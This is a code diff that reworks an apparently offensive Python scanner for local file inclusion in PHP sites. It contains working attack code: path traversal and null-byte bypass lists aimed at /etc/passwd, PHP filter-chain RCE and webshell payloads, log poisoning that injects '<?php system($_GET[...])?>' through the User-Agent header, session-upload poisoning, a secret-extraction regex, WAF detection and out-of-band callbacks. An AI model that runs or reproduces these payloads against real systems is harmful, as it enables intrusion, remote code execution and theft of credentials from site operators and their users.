-        bypass_patterns = [ f"{path_no_ext}%00", f"{path_no_ext}%00.php", f"{path_no_ext}%00.html", f"{path_no_ext}%00.jpg", f"{path_no_ext}%00.png", f"{path_no_ext}%00.txt", f"{path_no_ext}%00.inc", f"{path_no_ext}.php%00", f"{path_no_ext}.php%00.png", f"{path_no_ext}.php%00.jpg", f"{path_no_ext}.php%00.html", f"{path_no_ext}.php%00.txt", f"{path_no_ext}.php/.", f"{path_no_ext}.php%00.", f"{path_no_ext}.php/.", f"{path_no_ext}.php%00.pdf", f"{path_no_ext}%2ephp", f"{path_no_ext}.pHp", f"{path_no_ext}.PHP", f"{path_no_ext}.PhP", f"{path_no_ext}.phtml", f"{path_no_ext}.pHP", f"{path_no_ext}.Php", f"{path_no_ext}.phP", f"php://filter/convert.base64-encode/resource={clean_path}", f"php://filter/string.rot13/resource={clean_path}", f"php://filter/convert.iconv.utf-8.utf-16/resource={clean_path}", f"{clean_path}/.", f"{clean_path}/./.", f"{clean_path}/././.", f"{path_no_ext}%00.jpg%00", f"{path_no_ext}%00.png%00", f"{path_no_ext}%00.php%00", ]
+        bypass_patterns = [ f"{path_no_ext}%00", f"{path_no_ext}%00.php", f"{path_no_ext}%00.html", f"{path_no_ext}%00.jpg", f"{path_no_ext}%00.png", f"{path_no_ext}%00.txt", f"{path_no_ext}%00.inc", f"{path_no_ext}.php%00", f"{path_no_ext}.php%00.png", f"{path_no_ext}.php%00.jpg", f"{path_no_ext}.php%00.html", f"{path_no_ext}.php%00.txt", f"{path_no_ext}.php/.", f"{path_no_ext}.php%00.", f"{path_no_ext}.php%00.pdf", f"{path_no_ext}%2ephp", f"{path_no_ext}.pHp", f"{path_no_ext}.PHP", f"{path_no_ext}.PhP", f"{path_no_ext}.phtml", f"{path_no_ext}.pHP", f"{path_no_ext}.Php", f"{path_no_ext}.phP", f"php://filter/convert.base64-encode/resource={clean_path}", f"php://filter/string.rot13/resource={clean_path}", f"php://filter/convert.iconv.utf-8.utf-16/resource={clean_path}", f"{clean_path}/.", f"{clean_path}/./.", f"{clean_path}/././.", f"{path_no_ext}%00.jpg%00", f"{path_no_ext}%00.png%00", f"{path_no_ext}%00.php%00", ]
         variants.update(bypass_patterns)
         for pattern in bypass_patterns[:20]:
             variants.add(f"../../../{pattern}")
@@ -1261,121 +1191,24 @@ class PayloadGenerator:
         return list(payloads)
 
     def generate_filter_chain_payloads(self) -> List[str]:
-        if not self.enable_filter_chain:
+        if not self.enable_filter_chain or not self.filter_chain_generator:
             return []
         payloads = []
-        generator = PHPFilterChainGenerator()
-        try:
-            payloads.append(generator.build_shell_payload(self.rce_command))
-        except Exception:
-            pass
-        try:
-            payloads.append(generator.build_webshell_payload())
-        except Exception:
-            pass
-        try:
-            payloads.append(generator.generate("<?php phpinfo();?>"))
-        except Exception:
-            pass
-        try:
-            payloads.append(generator.generate("<?php echo file_get_contents('/etc/passwd');?>"))
-        except Exception:
-            pass
-        for prefix in self.WRAPWRAP_PREFIXES:
-            try:
-                wrapped = self._wrapwrap(prefix)
-                payloads.append(wrapped)
-            except Exception:
-                pass
-        return payloads
-
-    def _wrapwrap(self, prefix: str) -> str:
-        encoded = base64.b64encode(prefix.encode('utf-8')).decode('utf-8')
-        filler = "A" * ((4 - (len(encoded) % 4)) % 4)
-        encoded_padded = encoded + filler
-        chain = [
-            "convert.base64-encode",
-            "convert.base64-encode",
-            "convert.base64-decode",
-        ]
-        base_prefix = (
-            "convert.iconv.UTF8.CSISO2022KR|convert.base64-encode|convert.iconv.UTF8.UTF7|"
-        )
-        for char in encoded_padded:
-            conv = PHPFilterChainGenerator.CONVERSIONS.get(char)
-            if conv is None:
-                return f"php://filter/convert.base64-encode/resource=php://temp"
-            base_prefix += f"{conv}|convert.base64-decode|convert.base64-encode|convert.iconv.UTF8.UTF7|"
-        base_prefix = base_prefix.rstrip("|")
-        return f"php://filter/{base_prefix}|convert.base64-decode/resource=php://temp"
-
-    def generate_log_poisoning_payloads(self, marker: str = "") -> List[str]:
-        payloads = []
-        log_paths = [
-            "/var/log/apache2/access.log",
-            "/var/log/apache2/error.log",
-            "/var/log/nginx/access.log",
-            "/var/log/nginx/error.log",
-            "/var/log/httpd/access_log",
-            "/var/log/httpd/error_log",
-            "/var/log/auth.log",
-            "/var/log/syslog",
-            "/var/log/messages",
-            "/usr/local/apache2/logs/access_log",
-            "/usr/local/apache2/logs/error_log",
-            "/var/log/php-fpm/error.log",
-            "/var/log/php_errors.log",
-            "C:/xampp/apache/logs/access.log",
-            "C:/xampp/apache/logs/error.log",
-            "C:/wamp/logs/access.log",
-            "C:/wamp/logs/error.log",
-        ]
-        poisoned = f"<?php system($_GET['{marker or 'c'}']);?>"
-        for path in log_paths:
-            payloads.append(path)
-            payloads.append(f"../../../{path.lstrip('/')}")
-            payloads.append(f"php://filter/convert.base64-encode/resource={path}")
-            payloads.append(urllib.parse.quote(poisoned))
-        return payloads
-
-    def generate_session_poisoning_payloads(self, session_id: Optional[str] = None) -> List[str]:
-        sid = session_id or self.session_id
-        if not sid:
+        gen = self.filter_chain_generator
+        if not gen.is_available():
             return []
-        payloads = []
-        session_paths = [
-            f"/tmp/sess_{sid}",
-            f"/var/lib/php/sessions/sess_{sid}",
-            f"/var/lib/php5/sess_{sid}",
-            f"/var/lib/php7/sess_{sid}",
-            f"/var/lib/php8/sess_{sid}",
-            f"/var/lib/php/session/sess_{sid}",
-            f"/var/lib/php/sess_{sid}",
-            f"C:/Windows/Temp/sess_{sid}",
-            f"C:/xampp/tmp/sess_{sid}",
-            f"/tmp/sessions/sess_{sid}",
-        ]
-        for path in session_paths:
-            payloads.append(path)
-            payloads.append(f"php://filter/convert.base64-encode/resource={path}")
-            payloads.append(f"php://filter/convert.base64-decode/resource={path}")
-            payloads.append(f"php://filter/string.rot13/resource={path}")
-        return payloads
-
-    def generate_phar_payloads(self) -> List[str]:
-        payloads = []
-        phar_targets = [
-            "phar:///var/www/html/uploads/",
-            "phar:///tmp/",
-            "phar:///var/www/html/",
-            "phar://uploads/",
-            "phar:///var/www/uploads/",
-        ]
-        for target in phar_targets:
-            payloads.append(f"{target}test.phar/x")
-            payloads.append(f"{target}test.phar")
-            payloads.append(f"{target}test.jpg/x")
-            payloads.append(f"{target}test.jpg")
+        try:
+            p = gen.build_shell_payload(self.rce_command)
+            if p:
+                payloads.append(p)
+        except Exception:
+            pass
+        try:
+            p = gen.build_webshell_payload()
+            if p:
+                payloads.append(p)
+        except Exception:
+            pass
         return payloads
 
     def generate(self) -> Generator[str, None, None]:
@@ -1388,35 +1221,40 @@ class PayloadGenerator:
         for p in self.generate_filter_chain_payloads():
             yield p
 
-        for p in self.generate_log_poisoning_payloads():
-            yield p
-
-        for p in self.generate_session_poisoning_payloads():
-            yield p
-
-        for p in self.generate_phar_payloads():
+        for p in self.CLOUD_METADATA_PAYLOADS:
             yield p
 
         file_targets = self.custom_files if self.custom_files else self.FILE_TARGETS
         if self.target_dir:
             file_targets = [self.target_dir] + list(file_targets)
-        filter_chains = self.generate_filter_chains()
-        if self.intensity == "light":
-            filter_chains = filter_chains[:5]
-        elif self.intensity == "normal":
-            filter_chains = filter_chains[:15]
+
+        for target in file_targets[:15]:
+            yield target
+            yield f"../../../{target.lstrip('/')}"
+            yield f"php://filter/convert.base64-encode/resource={target}"
+
         yield from self.generate_specific_lab_bypasses()
+
         for target in file_targets:
             yield from self.generate_null_byte_bypasses(target)
+
         if self.intensity in ["aggressive", "normal"]:
             for target in file_targets:
                 yield from self.generate_extension_stripping_bypasses(target)
+
         for target in file_targets:
             yield target
             yield f"....//....//....//....//{target}"
             yield f"..%252f..%252f..%252f..%252f{target}"
             yield f"%252e%252e%252f%252e%252e%252f%252e%252e%252f{target}"
             yield f"..%2f..%2f..%2f..%2f{target}"
+
+        filter_chains = self.generate_filter_chains()
+        if self.intensity == "light":
+            filter_chains = filter_chains[:5]
+        elif self.intensity == "normal":
+            filter_chains = filter_chains[:15]
+
         for target in file_targets:
             path_variants = self.generate_path_variants(target)
             double_encoded = self.generate_double_encoding_variants(target)
@@ -1457,6 +1295,70 @@ class PayloadGenerator:
                 yield f"%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f{clean}"
 
 
+class WAFDetector:
+    @staticmethod
+    def detect(responses: List[requests.Response]) -> bool:
+        if not responses:
+            return False
+        blocked = 0
+        for r in responses:
+            if r.status_code in (403, 406, 429, 503):
+                blocked += 1
+            elif "cloudflare" in r.text.lower() or "incapsula" in r.text.lower() or "akamai" in r.text.lower():
+                blocked += 1
+        return blocked >= max(1, len(responses) // 3)
+
+
+class ParameterCrawler:
+    COMMON_PARAMS = ["page", "file", "include", "path", "doc", "view", "template", "load", "read", "url", "src", "lang", "content", "layout", "module", "action"]
+    COMMON_EXTENSIONS = [".php", ".html", ".inc", ".txt", ".json"]
+
+    @staticmethod
+    def crawl(base_url: str, client: HTTPClient, max_pages: int = 20) -> List[str]:
+        found = set()
+        try:
+            r = client.get(base_url)
+            if not r:
+                return []
+            for match in re.findall(r'[?&]([a-zA-Z_][a-zA-Z0-9_]*)=', r.text):
+                found.add(match)
+            for match in re.findall(r'<(?:a|link|script)[^>]+href=["\']([^"\']+)["\']', r.text, re.IGNORECASE):
+                if "?" in match:
+                    parsed = urlparse(urljoin(base_url, match))
+                    for k in parse_qs(parsed.query):
+                        found.add(k)
+        except Exception:
+            pass
+        return list(found) or ParameterCrawler.COMMON_PARAMS
+
+
+class SourceCodeAnalyzer:
+    INCLUDE_PATTERNS = [
+        r'include\s*\(?\s*[\'"]([^\'"]+)[\'"]',
+        r'require\s*\(?\s*[\'"]([^\'"]+)[\'"]',
+        r'include_once\s*\(?\s*[\'"]([^\'"]+)[\'"]',
+        r'require_once\s*\(?\s*[\'"]([^\'"]+)[\'"]',
+    ]
+    SECRET_PATTERNS = [
+        r'(?:password|passwd|pwd)\s*[=:]\s*[\'"]([^\'"]+)',
+        r'(?:api[_-]?key|apikey)\s*[=:]\s*[\'"]([^\'"]+)',
+        r'(?:secret|token)\s*[=:]\s*[\'"]([^\'"]+)',
+    ]
+
+    @staticmethod
+    def analyze(php_code: str) -> Dict:
+        result = {"includes": [], "secrets": []}
+        for pat in SourceCodeAnalyzer.INCLUDE_PATTERNS:
+            for m in re.findall(pat, php_code, re.IGNORECASE):
+                if m not in result["includes"]:
+                    result["includes"].append(m)
+        for pat in SourceCodeAnalyzer.SECRET_PATTERNS:
+            for m in re.findall(pat, php_code, re.IGNORECASE):
+                if m not in result["secrets"]:
+                    result["secrets"].append(m)
+        return result
+
+
 class ProgressAnimator(threading.Thread):
     def __init__(self, scanner):
         super().__init__(daemon=True)
@@ -1478,7 +1380,10 @@ class LFIScanner:
                  oob_client: Optional[OOBClient] = None,
                  enable_filter_chain: bool = True, rce_command: str = "id",
                  session_id: Optional[str] = None,
-                 analyze_secrets: bool = True):
+                 analyze_secrets: bool = True,
+                 filter_chain_generator: Optional[PHPFilterChainGenerator] = None,
+                 waf_bypass: bool = True,
+                 crawl: bool = False):
         self.client = client
         self.delay = delay
         self.threads = threads
@@ -1505,22 +1410,20 @@ class LFIScanner:
         self.cve_payloads: List[str] = []
         self.oob_client = oob_client
         self.oob_payloads: List[str] = []
-        self.oob_tokens: Dict[str, str] = {}
         self.enable_filter_chain = enable_filter_chain
         self.rce_command = rce_command
         self.session_id = session_id
         self.analyze_secrets = analyze_secrets
         self.rce_confirmed = False
-        self.session_data: Dict = {}
+        self.filter_chain_generator = filter_chain_generator or PHPFilterChainGenerator()
+        self.waf_bypass = waf_bypass
+        self.crawl = crawl
+        self.waf_detected = False
         signal.signal(signal.SIGINT, self._handle_stop)
 
     def _handle_stop(self, *_):
         print("\n\033[93m[!] Stopping scan...\033[0m")
         self.stop = True
-
-    def get_speed(self) -> float:
-        elapsed = time.time() - self.start_time
-        return self.tested / elapsed if elapsed > 0 else 0
 
     def save_results(self):
         if not self.output_file:
@@ -1532,7 +1435,7 @@ class LFIScanner:
                                      'detected_glibc_version': self.detected_glibc_version,
                                      'cve_payloads_used': len(self.cve_payloads),
                                      'rce_confirmed': self.rce_confirmed,
-                                     'oob_confirmed': len(self.oob_tokens)},
+                                     'waf_detected': self.waf_detected},
                        'findings': []}
             for finding in self.findings:
                 results['findings'].append({
@@ -1645,23 +1548,68 @@ class LFIScanner:
     def prepare_oob(self):
         if not self.oob_client:
             return
-        token = self.oob_client.generate_token()
-        self.oob_tokens[token] = "oob"
-        for p in self.oob_client.make_payloads(token):
-            self.oob_payloads.append(p)
-        print(f"\033[96m[*] OOB payloads prepared (token={token})\033[0m")
+        if not self.oob_client.start():
+            return
+        payload = self.oob_client.generate_payload()
+        if not payload:
+            return
+        if self.verbose:
+            print(f"\033[96m[*] OOB payload domain: {payload}\033[0m")
+        self.oob_payloads = [
+            f"http://{payload}/",
+            f"https://{payload}/",
+            f"php://filter/convert.base64-encode/resource=http://{payload}/",
+            f"php://filter/string.strip_tags/resource=http://{payload}/",
+        ]
 
     def _check_rce_marker(self, content: str, status_code: int) -> bool:
         if not content:
             return False
-        markers = ["uid=", "gid=", "groups=", "root:", "www-data", "Administrator"]
         if "id" in self.rce_command:
-            if re.search(r'uid=\d+\([^\)]+\)\s+gid=\d+', content):
+            if re.search(r'uid=\d+\([^)]+\)\s+gid=\d+\([^)]+\)', content):
                 return True
-        for marker in markers:
-            if marker in content:
+        if "whoami" in self.rce_command:
+            for marker in ["root", "www-data", "apache", "nginx", "nobody"]:
+                if re.search(rf'\b{marker}\b', content):
+                    return True
+        if "uname" in self.rce_command:
+            if "Linux" in content and ("x86_64" in content or "aarch64" in content):
                 return True
         return False
+
+    def _poison_log(self, url: str, marker: str = "c"):
+        payload = f"<?php system($_GET['{marker}']);?>"
+        headers = {"User-Agent": payload}
+        try:
+            self.client.get(url, headers=headers)
+            if self.verbose:
+                print(f"\033[90m[*] Log poisoning attempt sent with User-Agent payload\033[0m")
+        except Exception:
+            pass
+
+    def _poison_session(self, url: str, marker: str = "c"):
+        payload = f"<?php system($_GET['{marker}']);?>"
+        sid = self.session_id or self.client.session.cookies.get("PHPSESSID", "") or ""
+        if not sid:
+            return
+        boundary = "----WebKitFormBoundary" + ''.join(random.choices(string.ascii_letters + string.digits, k=16))
+        body = (
+            f"--{boundary}\r\n"
+            f'Content-Disposition: form-data; name="PHP_SESSION_UPLOAD_PROGRESS"\r\n\r\n'
+            f"x\r\n"
+            f"--{boundary}\r\n"
+            f'Content-Disposition: form-data; name="file"; filename="{payload}"\r\n'
+            f"Content-Type: application/octet-stream\r\n\r\n"
+            f"dummy\r\n"
+            f"--{boundary}--\r\n"
+        )
+        headers = {"Content-Type": f"multipart/form-data; boundary={boundary}"}
+        try:
+            self.client.post(url, body=body, headers=headers)
+            if self.verbose:
+                print(f"\033[90m[*] Session poisoning attempt sent (SID={sid})\033[0m")
+        except Exception:
+            pass
 
     def scan_payload(self, url: str, param: str, payload: str, candidate_list: List[Finding]):
         if self.stop:
@@ -1808,15 +1756,27 @@ class LFIScanner:
         return verified
 
     def verify_oob(self):
-        if not self.oob_client or not self.oob_tokens:
+        if not self.oob_client:
             return
-        print("\033[96m[*] Verifying OOB callbacks...\033[0m")
-        for token in list(self.oob_tokens.keys()):
-            if self.oob_client.wait_for_hit(token):
-                print(f"\033[92m[+] OOB callback received for token: {token}\033[0m")
-                self.oob_tokens[token] = "confirmed"
-            else:
-                self.oob_tokens[token] = "no-hit"
+        print("\033[96m[*] Polling OOB interactions...\033[0m")
+        for _ in range(10):
+            if self.stop:
+                break
+            interactions = self.oob_client.poll()
+            if interactions:
+                print(f"\033[92m[+] OOB callback received! ({len(interactions)} interactions)\033[0m")
+                self.findings.append(Finding(
+                    payload="oob",
+                    vuln_type="OOB_LFI",
+                    confidence=0.99,
+                    details={"interactions": len(interactions)},
+                    content_snippet=str(interactions[:1]),
+                    verified=True,
+                ))
+                return
+            time.sleep(3)
+        if self.verbose:
+            print("\033[93m[!] No OOB callback received.\033[0m")
 
     def scan(self, url: str, param: str):
         print(f"\033[96m[*] Target: {url}\033[0m")
@@ -1829,16 +1789,40 @@ class LFIScanner:
             print(f"\033[96m[*] Target directory: {self.target_dir}\033[0m")
         if self.target_files:
             print(f"\033[96m[*] Custom files: {len(self.target_files)}\033[0m")
-        if self.enable_filter_chain:
+        if self.enable_filter_chain and self.filter_chain_generator.is_available():
             print(f"\033[96m[*] Filter chain RCE: enabled (cmd={self.rce_command})\033[0m")
         if self.oob_client:
             print(f"\033[96m[*] OOB mode: enabled\033[0m")
         print()
 
+        if self.crawl:
+            print("\033[96m[*] Crawling parameters...\033[0m")
+            params = ParameterCrawler.crawl(url, self.client)
+            print(f"\033[96m[*] Discovered parameters: {params}\033[0m")
+            if param not in params:
+                params.append(param)
+        else:
+            params = [param]
+
         print("\033[96m[*] Establishing baseline...\033[0m")
         self.establish_baseline(url, param)
         if not self.baseline:
             print("\033[91m[!] Failed to establish baseline. Continuing anyway.\033[0m")
+
+        if self.waf_bypass:
+            test_payloads = ["../../../etc/passwd", "php://filter/convert.base64-encode/resource=/etc/passwd", "....//....//....//....//etc/passwd"]
+            test_responses = []
+            for tp in test_payloads:
+                safe = urllib.parse.quote(tp, safe='%')
+                if self.method == "GET":
+                    r = self.client.get(self._build_url(url, param, safe))
+                else:
+                    r = self.client.post(url, body=self._build_body(param, safe), headers={'Content-Type': 'application/x-www-form-urlencoded'})
+                if r:
+                    test_responses.append(r)
+            self.waf_detected = WAFDetector.detect(test_responses)
+            if self.waf_detected:
+                print("\033[93m[!] WAF detected. Consider reducing threads or increasing delay.\033[0m")
 
         self.fingerprint_php(url, param)
         if self.detected_php_version:
@@ -1854,70 +1838,73 @@ class LFIScanner:
 
         self.prepare_oob()
 
-        payload_generator = PayloadGenerator(
-            custom_files=self.target_files,
-            target_dir=self.target_dir,
-            intensity=self.intensity,
-            smart_mode=self.smart_mode,
-            doc_root=self.doc_root,
-            cve_payloads=self.cve_payloads,
-            enable_filter_chain=self.enable_filter_chain,
-            rce_command=self.rce_command,
-            oob_payloads=self.oob_payloads,
-            session_id=self.session_id,
-        )
-        seen = set()
-        payloads = []
-        for pl in payload_generator.generate():
-            if pl not in seen:
-                seen.add(pl)
-                payloads.append(pl)
-                if len(payloads) > 50000:
-                    break
-        print(f"\033[96m[*] Generated {len(payloads)} unique payloads\033[0m\n")
+        for current_param in params:
+            if self.stop:
+                break
+            print(f"\n\033[96m=== Testing parameter: {current_param} ===\033[0m")
+            self._poison_log(url)
+            self._poison_session(url)
 
-        candidates: List[Finding] = []
-        animator = ProgressAnimator(self)
-        animator.start()
-        try:
-            with ThreadPoolExecutor(max_workers=self.threads) as executor:
-                futures = []
-                for payload in payloads:
-                    if self.stop:
+            payload_generator = PayloadGenerator(
+                custom_files=self.target_files,
+                target_dir=self.target_dir,
+                intensity=self.intensity,
+                smart_mode=self.smart_mode,
+                doc_root=self.doc_root,
+                cve_payloads=self.cve_payloads,
+                enable_filter_chain=self.enable_filter_chain,
+                rce_command=self.rce_command,
+                oob_payloads=self.oob_payloads,
+                session_id=self.session_id,
+                filter_chain_generator=self.filter_chain_generator,
+            )
+            seen = set()
+            payloads = []
+            for pl in payload_generator.generate():
+                if pl not in seen:
+                    seen.add(pl)
+                    payloads.append(pl)
+                    if len(payloads) > 50000:
                         break
-                    futures.append(executor.submit(self.scan_payload, url, param, payload, candidates))
-                for future in as_completed(futures):
-                    if self.stop:
-                        break
-        finally:
-            animator.running = False
-            print()
+            print(f"\033[96m[*] Generated {len(payloads)} unique payloads for '{current_param}'\033[0m\n")
 
-        if self.stop:
-            print("\033[93m[!] Scan interrupted.\033[0m")
-            self.save_results()
-            return
+            candidates: List[Finding] = []
+            animator = ProgressAnimator(self)
+            animator.start()
+            try:
+                with ThreadPoolExecutor(max_workers=self.threads) as executor:
+                    futures = []
+                    for payload in payloads:
+                        if self.stop:
+                            break
+                        futures.append(executor.submit(self.scan_payload, url, current_param, payload, candidates))
+                    for future in as_completed(futures):
+                        if self.stop:
+                            break
+            finally:
+                animator.running = False
+                print()
 
-        print(f"\033[96m[*] Found {len(candidates)} candidate(s) with confidence > 0.5\033[0m")
-        if not candidates:
-            print("\033[91m[-] No candidates found. Exiting.\033[0m")
-            self.verify_oob()
-            self.save_results()
-            return
+            if self.stop:
+                print("\033[93m[!] Scan interrupted.\033[0m")
+                self.save_results()
+                return
 
-        if not self.no_validation:
-            print("\033[96m[*] Starting verification phase...\033[0m")
-            verified_findings = self.verify_candidates(url, param, candidates)
-            print(f"\033[96m[*] Verified {len(verified_findings)} finding(s)\033[0m")
-            self.findings = verified_findings
-        else:
-            self.findings = candidates
+            print(f"\033[96m[*] Found {len(candidates)} candidate(s) for '{current_param}'\033[0m")
+            if candidates and not self.no_validation:
+                print("\033[96m[*] Starting verification phase...\033[0m")
+                verified_findings = self.verify_candidates(url, current_param, candidates)
+                print(f"\033[96m[*] Verified {len(verified_findings)} finding(s)\033[0m")
+                self.findings.extend(verified_findings)
+            elif candidates:
+                self.findings.extend(candidates)
 
         self.verify_oob()
-
         self.summary()
         if self.output_file:
             self.save_results()
+        if self.oob_client:
+            self.oob_client.stop()
 
     def summary(self):
         print("\n\033[95m=== SUMMARY ===\033[0m")
@@ -1931,14 +1918,13 @@ class LFIScanner:
             print(f"CVE payloads used: {len(self.cve_payloads)}")
         if self.rce_confirmed:
             print("\033[92m[+] RCE CONFIRMED ON TARGET\033[0m")
-        if self.oob_tokens:
-            confirmed = sum(1 for v in self.oob_tokens.values() if v == "confirmed")
-            print(f"OOB callbacks: {confirmed}/{len(self.oob_tokens)}")
+        if self.waf_detected:
+            print("\033[93m[!] WAF was detected during scan\033[0m")
         all_secrets: Dict[str, List[str]] = {}
         if self.findings:
             for f in self.findings:
                 verified_mark = " \033[92m[VERIFIED]\033[0m" if f.verified else ""
-                print(f"{f.vuln_type} (conf={f.confidence:.2f}){verified_mark}: {f.payload}")
+                print(f"{f.vuln_type} (conf={f.confidence:.2f}){verified_mark}: {f.payload[:80]}")
                 if f.details.get('passwd_count'):
                     print(f"  \033[92mEntries extracted: {f.details['passwd_count']}\033[0m")
                 if f.details.get('secrets') and self.analyze_secrets:
@@ -1960,18 +1946,13 @@ class LFIScanner:
                 print(f"\033[93m{stype}\033[0m ({len(unique)}):")
                 for v in unique[:5]:
                     print(f"  {v}")
-        if self.oob_tokens:
-            print("\n\033[95m=== OOB CALLBACKS ===\033[0m")
-            for token, status in self.oob_tokens.items():
-                color = "\033[92m" if status == "confirmed" else "\033[91m"
-                print(f"{color}{token}: {status}\033[0m")
 
 
 def main():
     warnings.filterwarnings("ignore")
     parser = argparse.ArgumentParser()
     parser.add_argument("url")
-    parser.add_argument("param")
+    parser.add_argument("param", nargs="?", default=None, help="Parameter to test (optional if --crawl)")
     parser.add_argument("--proxy", help="Authenticate via proxy user:pass@proxydomain.com:port")
     parser.add_argument("--delay", type=float, default=0.05)
     parser.add_argument("--threads", type=int, default=20)
@@ -1991,12 +1972,26 @@ def main():
     parser.add_argument("--verbose", "-v", action="store_true")
     parser.add_argument("--smart", action="store_true", help="Smart mode: use path disclosures to optimize payloads")
     parser.add_argument("--no-validation", action="store_true", help="Skip verification phase (faster but less accurate)")
-    parser.add_argument("--oob-url", help="OOB callback base URL (interactsh/Burp Collaborator/custom)")
+    parser.add_argument("--oob-provider", choices=["interactsh", "webhook"], default="interactsh", help="OOB provider")
+    parser.add_argument("--interactsh-binary", default="interactsh-client", help="Path to interactsh-client")
+    parser.add_argument("--webhook-token", help="webhook.site token for OOB fallback")
     parser.add_argument("--rce-command", default="id", help="Command to execute via filter-chain RCE")
     parser.add_argument("--no-filter-chain", action="store_true", help="Disable filter-chain RCE payloads")
+    parser.add_argument("--filter-chain-generator", help="Path to php_filter_chain_generator.py")
     parser.add_argument("--session-id", help="Session ID for session poisoning payloads")
     parser.add_argument("--no-secrets", action="store_true", help="Disable secret extraction analysis")
+    parser.add_argument("--crawl", action="store_true", help="Crawl parameters from target")
+    parser.add_argument("--no-waf-bypass", action="store_true", help="Disable WAF detection")
+    parser.add_argument("--login-url", help="Login URL for authenticated scanning")
+    parser.add_argument("--login-user", help="Username for login")
+    parser.add_argument("--login-pass", help="Password for login")
+    parser.add_argument("--login-user-field", default="username", help="Username form field name")
+    parser.add_argument("--login-pass-field", default="password", help="Password form field name")
     args = parser.parse_args()
+
+    if not args.param and not args.crawl:
+        parser.error("either param or --crawl is required")
+
     Banner.show()
 
     target_files = []
@@ -2044,9 +2039,39 @@ def main():
         max_retries=2
     )
 
+    if args.login_url and args.login_user and args.login_pass:
+        try:
+            session = requests.Session()
+            session.verify = not args.insecure
+            login_page = session.get(args.login_url, timeout=args.timeout)
+            csrf = ""
+            if login_page:
+                m = re.search(r'name=["\']csrf[^"\']*["\']\s+value=["\']([^"\']+)', login_page.text, re.IGNORECASE)
+                if m:
+                    csrf = m.group(1)
+            data = {
+                args.login_user_field: args.login_user,
+                args.login_pass_field: args.login_pass,
+            }
+            if csrf:
+                data["csrf_token"] = csrf
+                data["csrfmiddlewaretoken"] = csrf
+            session.post(args.login_url, data=data, timeout=args.timeout)
+            client.session.cookies.update(session.cookies)
+            print("\033[92m[+] Logged in successfully\033[0m")
+        except Exception as e:
+            print(f"\033[91m[!] Login failed: {e}\033[0m")
+
     oob_client = None
-    if args.oob_url:
-        oob_client = OOBClient(args.oob_url)
+    if args.oob_provider == "interactsh":
+        oob_client = OOBClient(provider="interactsh", interactsh_binary=args.interactsh_binary)
+    elif args.oob_provider == "webhook":
+        oob_client = OOBClient(provider="webhook", webhook_token=args.webhook_token)
+
+    filter_chain_generator = PHPFilterChainGenerator(generator_path=args.filter_chain_generator) if not args.no_filter_chain else None
+    if filter_chain_generator and not filter_chain_generator.is_available() and not args.no_filter_chain:
+        print("\033[93m[!] php_filter_chain_generator.py not found. Filter-chain RCE disabled.\033[0m")
+        filter_chain_generator = None
 
     session_id = args.session_id or cookies.get("PHPSESSID") or client.session.cookies.get("PHPSESSID")
 
@@ -2064,12 +2089,22 @@ def main():
         smart_mode=args.smart,
         no_validation=args.no_validation,
         oob_client=oob_client,
-        enable_filter_chain=not args.no_filter_chain,
+        enable_filter_chain=not args.no_filter_chain and filter_chain_generator is not None,
         rce_command=args.rce_command,
         session_id=session_id,
         analyze_secrets=not args.no_secrets,
+        filter_chain_generator=filter_chain_generator,
+        waf_bypass=not args.no_waf_bypass,
+        crawl=args.crawl,
     )
-    scanner.scan(args.url, args.param)
+    params = [args.param] if args.param else []
+    if args.crawl:
+        if args.param:
+            params = [args.param]
+    else:
+        params = [args.param]
+    for p in params:
+        scanner.scan(args.url, p)
 
 
 if __name__ == "__main__":
